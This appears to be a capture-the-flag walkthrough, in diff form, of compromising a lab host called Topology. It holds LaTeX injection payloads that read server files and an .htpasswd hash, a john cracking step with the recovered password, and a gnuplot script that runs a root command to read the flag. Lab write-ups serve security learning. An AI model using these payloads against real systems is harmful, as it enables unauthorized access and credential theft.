@@ -1,0 +1,149 @@
+--------
+Topology
+--------
+
+sudo nmap 10.129.108.151 -p- -sCVS --min-rate 4000
+
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-02 13:21 EST
+Nmap scan report for 10.129.108.151
+Host is up (0.0083s latency).
+Not shown: 65533 closed tcp ports (reset)
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 8.2p1 Ubuntu 4ubuntu0.7 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   3072 dc:bc:32:86:e8:e8:45:78:10:bc:2b:5d:bf:0f:55:c6 (RSA)
+|   256 d9:f3:39:69:2c:6c:27:f1:a9:2d:50:6c:a7:9f:1c:33 (ECDSA)
+|_  256 4c:a6:50:75:d0:93:4f:9c:4a:1b:89:0a:7a:27:08:d7 (ED25519)
+80/tcp open  http    Apache httpd 2.4.41 ((Ubuntu))
+|_http-server-header: Apache/2.4.41 (Ubuntu)
+|_http-title: Miskatonic University | Topology Group
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 13.10 seconds
+------------------------------------------------------------------------------------------------
+
+echo 10.129.108.151 topology.htb  status.topology.htb dev.topology.htb latex.topology.htb| sudo tee -a /etc/hosts
+------------------------------------------------------------------------------------------------
+
+ffuf -u http://topology.htb/   -H 'Host: FUZZ.topology.htb'   -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt   -ac -t 20
+
+...
+stats                   [Status: 200, Size: 108, Words: 5, Lines: 6, Duration: 9ms]
+dev                     [Status: 401, Size: 463, Words: 42, Lines: 15, Duration: 1407ms]
+...
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+curl -i http://topology.htb | grep topology
+
+...
+<p>• <a href="http://latex.topology.htb/equation.php">LaTeX Equation Generator</a> - create .PNGs of LaTeX
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+feroxbuster -u http://latex.topology.htb -w /usr/share/wordlists/dirb/common.txt --add-slash
+
+...
+200      GET        0l        0w        0c http://latex.topology.htb/equationtest.out
+200      GET       16l       73w     4813c http://latex.topology.htb/equationtest.png
+200      GET        5l       34w     2339c http://latex.topology.htb/example.png
+200      GET        9l       65w      502c http://latex.topology.htb/header.tex
+200      GET       18l       18w      662c http://latex.topology.htb/equationtest.aux
+200      GET        7l        8w      112c http://latex.topology.htb/equationtest.tex
+200      GET       82l      217w     2489c http://latex.topology.htb/equation.php
+200      GET      414l     1756w    17387c http://latex.topology.htb/equationtest.log
+200      GET      199l      800w    52029c http://latex.topology.htb/equationtest.pdf
+200      GET        7l       27w     1886c http://latex.topology.htb/demo/greek.png
+200      GET        6l       24w     1667c http://latex.topology.htb/demo/summ.png
+200      GET        5l       31w     1817c http://latex.topology.htb/demo/fraction.png
+200      GET        9l       28w     1950c http://latex.topology.htb/demo/sqrt.png
+...
+[####################] - 14s     4614/4614    333/s   http://latex.topology.htb/ => Directory listing (add --scan-dir-listings to scan)
+[####################] - 4s      4614/4614    1227/s  http://latex.topology.htb/tempfiles/ => Directory listing (add --scan-dir-listings to scan)
+[####################] - 8s      4614/4614    613/s   http://latex.topology.htb/demo/ => Directory listing (add --scan-dir-listings to scan)
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+curl -i http://latex.topology.htb/header.tex
+
+HTTP/1.1 200 OK
+Date: Wed, 02 Dec 2026 18:55:53 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Last-Modified: Tue, 17 Jan 2023 17:26:29 GMT
+ETag: "1f6-5f27900123aeb"
+Accept-Ranges: bytes
+Content-Length: 502
+Content-Type: text/x-tex
+
+% vdaisley's default latex header for beautiful documents
+\usepackage[utf8]{inputenc} % set input encoding
+\usepackage{graphicx} % for graphic files
+\usepackage{eurosym} % euro currency symbol
+\usepackage{times} % set nice font, tex default font is not my style
+\usepackage{listings} % include source code files or print inline code
+\usepackage{hyperref} % for clickable links in pdfs
+\usepackage{mathtools,amssymb,amsthm} % more default math packages
+\usepackage{mathptmx} % math mode with times font
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+curl -i http://latex.topology.htb/equationtest.tex
+
+HTTP/1.1 200 OK
+Date: Wed, 02 Dec 2026 18:57:51 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Last-Modified: Tue, 17 Jan 2023 17:26:29 GMT
+ETag: "70-5f27900123aeb"
+Accept-Ranges: bytes
+Content-Length: 112
+Content-Type: text/x-tex
+
+\documentclass{standalone}
+\input{header}
+\begin{document}
+
+$ \int_{a}^b\int_{c}^d f(x,y)dxdy $
+
+\end{document}
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+$\lstinputlisting{/etc/apache2/sites-available/000-default.conf}$
+---
+
+$\lstinputlisting{/var/www/dev/.htpasswd}$
+---
+
+echo 'vdaisley:$apr1$1ONUB/S2$58eeNVirnRDB5zAIbIxTY0' > hash
+---
+
+john --wordlist=/usr/share/wordlists/rockyou.txt hash
+...
+calculus20       (vdaisley)
+...
+-------
+
+john --show hash
+
+vdaisley:calculus20
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+ssh vdaisley@topology.htb
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+id
+uid=1007(vdaisley) gid=1007(vdaisley) groups=1007(vdaisley)
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+upload pspy and search binery files
+...
+/opt/gnuplot/getdata.sh
+...
+--------------------------------------------------------------------------------------------------------------------------------------------
+
+cat > /opt/gnuplot/custom.plt << EOF
+  set print "/dev/shm/output"
+  output = system("cat /root/root.txt")
+  print(output)
+EOF
+---
+vdaisley@topology:/dev/shm$ cat output
+
+3aab4760bcff79df2d1ba04551e9cde4
+--------------------------------------------------------------------------------------------------------------------------------------------
